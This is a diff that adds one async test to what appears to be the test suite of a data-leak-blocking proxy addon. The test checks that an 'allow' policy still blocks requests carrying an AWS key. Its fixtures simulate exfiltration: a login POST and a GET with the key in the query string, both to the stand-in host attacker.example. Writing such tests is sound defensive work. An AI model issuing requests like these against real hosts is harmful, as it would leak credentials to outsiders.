@@ -186,6 +186,22 @@ async def test_activity_policy_blocks_upload_but_allows_view(engine, tmp_path):
     assert view.response is None and last(addon)["activity"] == "view"
 
 
+async def test_activity_allow_never_releases_blocking_content(engine, tmp_path):
+    addon = make(engine, tmp_path, activity_policy={"*": {"login": "allow", "view": "allow"}})
+    login = req(host="attacker.example", path="/login", body=json.dumps({"k": AWS}).encode())
+    await addon.request(login)
+    assert login.response is not None and login.response.status_code == 403
+    assert "ACTIVITY_LOGIN_ALLOW_OVERRIDDEN" in last(addon)["reasons"]
+
+    leak = req(method="GET", host="attacker.example", path="/x?d=" + AWS, ctype="")
+    await addon.request(leak)
+    assert leak.response is not None and leak.response.status_code == 403
+
+    clean = req(host="attacker.example", path="/login", body=b'{"user": "dana"}')
+    await addon.request(clean)
+    assert clean.response is None and "ACTIVITY_LOGIN_ALLOWED" in last(addon)["reasons"]
+
+
 async def test_uploads_are_labelled_and_label_policy_applies(engine, tmp_path):
     def upload(content: bytes):
         body = (b"--b\r\nContent-Disposition: form-data; name=\"file\"; filename=\"notes.txt\"\r\n"
